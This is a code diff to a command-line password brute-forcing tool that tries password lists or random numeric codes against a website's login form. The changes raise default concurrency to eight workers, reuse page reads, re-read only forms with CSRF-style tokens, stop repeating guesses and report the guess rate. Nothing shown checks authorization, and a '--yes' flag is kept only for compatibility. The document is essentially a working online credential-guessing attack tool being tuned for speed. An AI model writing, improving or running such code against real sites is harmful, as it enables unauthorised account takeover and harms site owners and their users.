@@ -1095,7 +1095,8 @@ class LoginPage:
     """
 
     def __init__(self, url: str, timeout: float = 8.0,
-                 user_field: str = "", pass_field: str = "") -> None:
+                 user_field: str = "", pass_field: str = "",
+                 source: "LoginPage | None" = None) -> None:
         self.url = norm_url(url)
         self.timeout = timeout
         self.user_override = user_field
@@ -1108,7 +1109,22 @@ class LoginPage:
         self.pass_field = "password"
         self.error = ""
         self.wall = ""
-        self.ready = self.refresh()
+        self.ready = self._adopt(source) if source is not None else self.refresh()
+
+    def _adopt(self, other: "LoginPage") -> bool:
+        """Copy a page that was already read, instead of fetching it again.
+
+        Every worker used to pay one GET just to learn fields the first read
+        already had. Only a token-bearing form needs its own read, because each
+        worker keeps its own cookie jar.
+        """
+        self.method = other.method
+        self.hidden = dict(other.hidden)
+        self.user_field = other.user_field
+        self.pass_field = other.pass_field
+        self.error = other.error
+        self.wall = other.wall
+        return other.ready
 
     def refresh(self) -> bool:
         r = self.browser.get(self.path)
@@ -1224,10 +1240,14 @@ class DirectPage:
 
 
 def _shape(r: dict) -> dict:
+    text = r.get("text") or ""
+    # text_l is the same string lowercased once. _judge runs per attempt and
+    # used to re-lower the whole baseline page every time.
     return {"status": r.get("status", 0),
             "location": r.get("headers", {}).get("location", ""),
             "size": len(r.get("body", b"")),
-            "text": r.get("text") or ""}
+            "text": text,
+            "text_l": text.lower()}
 
 
 def _judge(base: dict, r: dict, success_text: str, fail_text: str) -> tuple[bool, str]:
@@ -1257,7 +1277,7 @@ def _judge(base: dict, r: dict, success_text: str, fail_text: str) -> tuple[bool
 
     if fail_text:
         marker = fail_text.lower()
-        if marker in base["text"].lower() and marker not in text:
+        if marker in base["text_l"] and marker not in text:
             return True, "failure text gone"
 
     size = len(r.get("body", b""))
@@ -1306,23 +1326,6 @@ def _blocked(r: dict) -> str:
     return ""
 
 
-def _short_block(why: str) -> str:
-    """The table cell version of a block reason - the full one goes below it."""
-    if "block page" in why:
-        return "block page"
-    if "refused the request" in why:
-        return "403"
-    if "nothing is at that address" in why:
-        return "404"
-    if "no response" in why:
-        return "no response"
-    if "throttling" in why:
-        return "429"
-    if "server is failing" in why:
-        return "server error"
-    return "refused"
-
-
 def _next_step(why: str, mode: str) -> str:
     """What to try after a wall, in plain words, matched to what the wall was."""
     if "throttling" in why:
@@ -1344,9 +1347,14 @@ def _attempt_worker(page: str, timeout: float, user: str, success_text: str,
                     stop: threading.Event, results: list, bases: list,
                     warnings: list, refresh_every: int = 25,
                     user_field: str = "", pass_field: str = "",
-                    mode: str = "form", probe: dict | None = None) -> None:
-    maker = DirectPage if mode == "direct" else LoginPage
-    form = maker(page, timeout, user_field, pass_field)
+                    mode: str = "form", probe: dict | None = None,
+                    shared: object = None) -> None:
+    if mode == "direct":
+        form = DirectPage(page, timeout, user_field, pass_field)
+    else:
+        # shared carries the fields a page read already produced, so a worker
+        # does not spend a GET re-learning them.
+        form = LoginPage(page, timeout, user_field, pass_field, source=shared)
     if not form.ready:
         with lock:
             results.append((0, "", 0, 0, "", "form error", form.error))
@@ -1418,7 +1426,10 @@ def _attempt_worker(page: str, timeout: float, user: str, success_text: str,
             stop.set()
             return
         if r.get("status", 0) in (403, 419, 429, 503):
-            form.refresh()
+            # Only a token-bearing form is worth re-reading here; on a plain
+            # form this was a wasted GET in the middle of the run.
+            if _tokenised(form):
+                form.refresh()
             time.sleep(max(delay, 0.8))
             continue
         if refresh_every and tries % refresh_every == 0:
@@ -1427,17 +1438,15 @@ def _attempt_worker(page: str, timeout: float, user: str, success_text: str,
             time.sleep(delay)
 
 
-def _classes(value: str) -> str:
-    parts = []
-    if any(c.islower() for c in value):
-        parts.append("lower")
-    if any(c.isupper() for c in value):
-        parts.append("upper")
-    if any(c.isdigit() for c in value):
-        parts.append("digit")
-    if any(not c.isalnum() for c in value):
-        parts.append("symbol")
-    return "+".join(parts) or "empty"
+# A hidden field whose name holds one of these goes stale, so the page has to
+# be read again mid-run. A plain form never does.
+TOKEN_HINTS = ("csrf", "token", "nonce", "authenticity", "_wpnonce", "sessid")
+
+
+def _tokenised(form) -> bool:
+    """Does this form carry a token that expires between attempts?"""
+    return any(any(hint in name.lower() for hint in TOKEN_HINTS)
+               for name in getattr(form, "hidden", ()))
 
 
 def _run_attempts(page: str, a, values, label: str) -> int:
@@ -1471,7 +1480,11 @@ def _run_attempts(page: str, a, values, label: str) -> int:
         print(style(f"  what next  {_next_step(wall, mode)}", DIM, GREY))
         return 1
 
-    workers = max(1, a.workers)
+    workers = max(1, min(64, int(getattr(a, "workers", 1) or 1)))
+    # Re-reading the page mid-run costs one whole GET and buys nothing on a form
+    # with no expiring token - the 419/440/429 branch already refreshes when the
+    # server says the session went stale.
+    every = 25 if _tokenised(form) else 0
     lock = threading.Lock()
     counter = [0]
     stop = threading.Event()
@@ -1487,7 +1500,8 @@ def _run_attempts(page: str, a, values, label: str) -> int:
             target=_attempt_worker,
             args=(page, a.timeout, a.user, a.success_text, a.fail_text, a.delay,
                   values, lock, counter, stop, results, bases, warnings,
-                  25, a.user_field, a.pass_field, mode, probe),
+                  every, a.user_field, a.pass_field, mode, probe,
+                  None if every else form),
             daemon=True)
         t.start()
         threads.append(t)
@@ -1517,45 +1531,26 @@ def _run_attempts(page: str, a, values, label: str) -> int:
 
     accepted = [row for row in results if row[5] == "accepted"]
     stopped = [row for row in results if row[5] == "blocked"]
-    rows = [(str(idx), value, str(status), f"{size} B", location or "-",
-             f"accepted - {why}" if verdict == "accepted"
-             else (f"blocked - {_short_block(why)}" if verdict == "blocked" else "rejected"))
-            for idx, value, status, size, location, verdict, why in results]
-    if rows:
-        shown = rows if len(rows) <= 40 else rows[:40]
-        title = "attempts" if len(rows) <= 40 else f"attempts - first 40 of {len(rows)}"
-        _report(title, shown, ("#", "password", "status", "size", "redirect", "verdict"))
-        if len(rows) > 40:
-            print(style(f"  {len(rows) - 40} more attempt(s) in the saved file", DIM, GREY))
+    tried = len(results)
 
+    # Only what was accepted is printed. A rejected attempt proves nothing the
+    # one-line summary does not, and 200 of them buried the one row that
+    # mattered. Every attempt still lands in the saved json.
     if accepted:
-        idx, value, _status, _size, _loc, _verdict, why = accepted[0]
-        print(style(f"  accepted  {value!r}  on attempt {idx}  ({why})", GREEN))
+        for idx, value, _status, _size, _loc, _verdict, why in accepted:
+            print(style(f"  accepted  {value!r}  on attempt {idx}  ({why})", GREEN))
+    elif stopped:
+        idx, _v, _s, _z, _l, _ver, why = stopped[0]
+        print(style(f"  stopped   at attempt {idx} - {why}", YELLOW))
+        print(style(f"  what next  {_next_step(why, mode)}", DIM, GREY))
     else:
-        wall = stopped
-        if wall:
-            idx, _v, _s, _z, _l, _ver, why = wall[0]
-            print(style(f"  stopped   at attempt {idx} - {why}", YELLOW))
-            print(style(f"  what next  {_next_step(why, mode)}", DIM, GREY))
-        else:
-            print(style(f"  no accepted value in {len(results)} attempt(s)"
-                        f"  -  {elapsed:.1f}s", YELLOW))
-            print(style("  what next  try --success-text with a word only the logged-in "
-                        "page shows", DIM, GREY))
+        print(style(f"  no accepted value in {tried} attempt(s)", YELLOW))
+        print(style("  what next  try --success-text with a word only the logged-in "
+                    "page shows", DIM, GREY))
 
-    attempted = [row[1] for row in results if row[1]]
-    if attempted:
-        analysis = [(value, str(len(value)), f"{entropy(value):.2f}", _classes(value))
-                    for value in attempted[:20]]
-        title = ("value analysis" if len(attempted) <= 20
-                 else f"value analysis - first 20 of {len(attempted)}")
-        # print_table, not _report: the count belongs to the attempts table
-        # above, and a second "N row(s)" under a different table reads as two
-        # results.
-        print(style(f"  {title}", BOLD, PURPLE))
-        print()
-        print_table(analysis, ("value", "length", "entropy", "classes"), gap="   ")
-        print()
+    rate = tried / elapsed if elapsed > 0 else 0.0
+    print(style(f"  tried     {tried} value(s) in {elapsed:.1f}s  -  {rate:,.0f}/s",
+                DIM, GREY))
 
     out = a.output or os.path.join(
         ensure_state("jobs"),
@@ -1601,8 +1596,9 @@ def _common_args(p, extra: str) -> None:
                    help="the word a rejected attempt shows (default: invalid)")
     p.add_argument("--delay", type=float, default=0.0,
                    help="seconds to wait between attempts")
-    p.add_argument("--workers", type=int, default=1,
-                   help="how many attempts run at the same time")
+    p.add_argument("--workers", type=int, default=8,
+                   help="how many attempts run at the same time (default 8; "
+                        "lower it to 1 if the site starts throttling)")
     p.add_argument("--timeout", type=float, default=8.0, help="seconds per request")
     p.add_argument("--output", default="", help="where to save the json report")
     p.add_argument("--yes", action="store_true", help="accepted for compatibility")
@@ -1613,7 +1609,8 @@ def _common_args(p, extra: str) -> None:
 
 @register("passlist", "website",
           "try a list of passwords against one login page",
-          "szn passlist <url> [--list file] [--count 50] [--user admin] [--output file]",
+          "szn passlist <url> [--list file] [--count 50] [--user admin] [--workers 8] "
+          "[--output file]",
           aliases=("password-BF", "passbf", "pbf"),
           params=(
               Param("login page", "", "text",
@@ -1626,6 +1623,9 @@ def _common_args(p, extra: str) -> None:
                     "how many entries from the list to try; 0 means the whole list", 50),
               Param("wait between", "--delay", "float",
                     "seconds between attempts; raise it if the site throttles", 0.0),
+              Param("at a time", "--workers", "int",
+                    "how many attempts run at once; 8 is the default, 1 is one "
+                    "at a time", 8),
               Param("save to", "--output", "text", "where the json report goes"),
           ))
 def cmd_passlist(argv):
@@ -1654,7 +1654,8 @@ def cmd_passlist(argv):
 @register("random", "website",
           "try random numbers, or a passlist, against one login page",
           "szn random <url> [--mode form|direct] [--source numbers|passlist] "
-          "[--length 6] [--list file] [--count 100] [--user admin] [--output file]",
+          "[--length 6] [--list file] [--count 100] [--user admin] [--workers 8] "
+          "[--output file]",
           aliases=("randbf", "numbf"),
           params=(
               Param("login page", "", "text",
@@ -1681,6 +1682,9 @@ def cmd_passlist(argv):
                     "the account to try; a page with no user field ignores it", "admin"),
               Param("wait between", "--delay", "float",
                     "seconds between attempts; raise it if the site throttles", 0.0),
+              Param("at a time", "--workers", "int",
+                    "how many attempts run at once; 8 is the default, 1 is one "
+                    "at a time", 8),
               Param("save to", "--output", "text", "where the json report goes"),
           ))
 def cmd_random(argv):
@@ -1721,10 +1725,17 @@ def cmd_random(argv):
                              f"passlist ({len(values)} value(s))")
 
     def gen():
-        made = 0
-        while limit == 0 or made < limit:
-            made += 1
-            yield "".join(secrets.choice(DIGITS) for _ in range(length))
+        # One draw per value instead of one per digit, and never the same value
+        # twice: a repeat is a wasted attempt, and a short length used to spend
+        # most of a run resending numbers already tried.
+        space = 10 ** length
+        seen: set[str] = set()
+        while (limit == 0 or len(seen) < limit) and len(seen) < space:
+            value = str(secrets.randbelow(space)).zfill(length)
+            if value in seen:
+                continue
+            seen.add(value)
+            yield value
 
     scope = f"{limit} value(s)" if limit else "until stopped"
     return _run_attempts(norm_url(a.url), a, gen(),
